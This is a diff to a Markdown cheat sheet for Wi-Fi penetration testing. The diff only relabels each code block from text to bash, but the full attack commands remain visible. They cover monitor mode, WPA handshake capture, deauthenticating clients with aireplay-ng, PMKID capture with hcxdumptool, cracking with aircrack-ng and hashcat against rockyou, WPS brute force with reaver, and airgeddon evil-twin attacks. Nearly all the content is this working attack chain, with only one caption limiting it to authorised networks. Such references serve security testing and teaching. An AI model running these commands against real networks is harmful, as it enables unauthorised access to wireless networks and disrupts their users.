@@ -40,25 +40,25 @@ Interface and channel changes affect the adapter's current connection. Use the i
 <summary>Monitor Mode &amp; Discovery</summary>
 
 {% code title="run before enabling monitor mode" overflow="wrap" %}
-```text
+```bash
 sudo airmon-ng check kill
 ```
 {% endcode %}
 
 {% code title="requires a monitor-capable card" overflow="wrap" %}
-```text
+```bash
 sudo airmon-ng start wlan0
 ```
 {% endcode %}
 
 {% code title="discovery" overflow="wrap" %}
-```text
+```bash
 sudo airodump-ng wlan0mon
 ```
 {% endcode %}
 
 {% code title="5GHz networks" overflow="wrap" %}
-```text
+```bash
 sudo airodump-ng --band a wlan0mon
 ```
 {% endcode %}
@@ -70,19 +70,19 @@ sudo airodump-ng --band a wlan0mon
 <summary>WPA/WPA2 Handshake Capture</summary>
 
 {% code title="-w writes capture-01.cap" overflow="wrap" %}
-```text
+```bash
 sudo airodump-ng --bssid AA:BB:CC:DD:EE:FF -c 6 -w capture wlan0mon
 ```
 {% endcode %}
 
 {% code title="authorized/owned networks only" overflow="wrap" %}
-```text
+```bash
 sudo aireplay-ng --deauth 5 -a AA:BB:CC:DD:EE:FF -c <client> wlan0mon
 ```
 {% endcode %}
 
 {% code title="validation" overflow="wrap" %}
-```text
+```bash
 aircrack-ng capture-01.cap
 ```
 {% endcode %}
@@ -94,13 +94,13 @@ aircrack-ng capture-01.cap
 <summary>PMKID (Clientless) Capture</summary>
 
 {% code title="works against PMKID-enabled APs" overflow="wrap" %}
-```text
+```bash
 sudo hcxdumptool -i wlan0mon -o pmkid.pcapng --enable_status=1
 ```
 {% endcode %}
 
 {% code title="modern unified format" overflow="wrap" %}
-```text
+```bash
 hcxpcapngtool -o hash.22000 pmkid.pcapng
 ```
 {% endcode %}
@@ -112,25 +112,25 @@ hcxpcapngtool -o hash.22000 pmkid.pcapng
 <summary>Cracking</summary>
 
 {% code title="CPU" overflow="wrap" %}
-```text
+```bash
 aircrack-ng -w rockyou.txt -b AA:BB:CC:DD:EE:FF capture-01.cap
 ```
 {% endcode %}
 
 {% code title="hashcat mode 22000" overflow="wrap" %}
-```text
+```bash
 hashcat -m 22000 hash.22000 rockyou.txt
 ```
 {% endcode %}
 
 {% code title="targeted brute force" overflow="wrap" %}
-```text
+```bash
 hashcat -m 22000 hash.22000 -a 3 ?d?d?d?d?d?d?d?d
 ```
 {% endcode %}
 
 {% code title="backward compatibility" overflow="wrap" %}
-```text
+```bash
 hashcat -m 2500 capture.hccapx wordlist.txt
 ```
 {% endcode %}
@@ -142,13 +142,13 @@ hashcat -m 2500 capture.hccapx wordlist.txt
 <summary>WPS, Evil Twin &amp; Notes</summary>
 
 {% code title="slow; many APs rate-limit/lock" overflow="wrap" %}
-```text
+```bash
 sudo reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -vv
 ```
 {% endcode %}
 
 {% code title="social-engineering AP attacks" overflow="wrap" %}
-```text
+```bash
 sudo airgeddon
 ```
 {% endcode %}
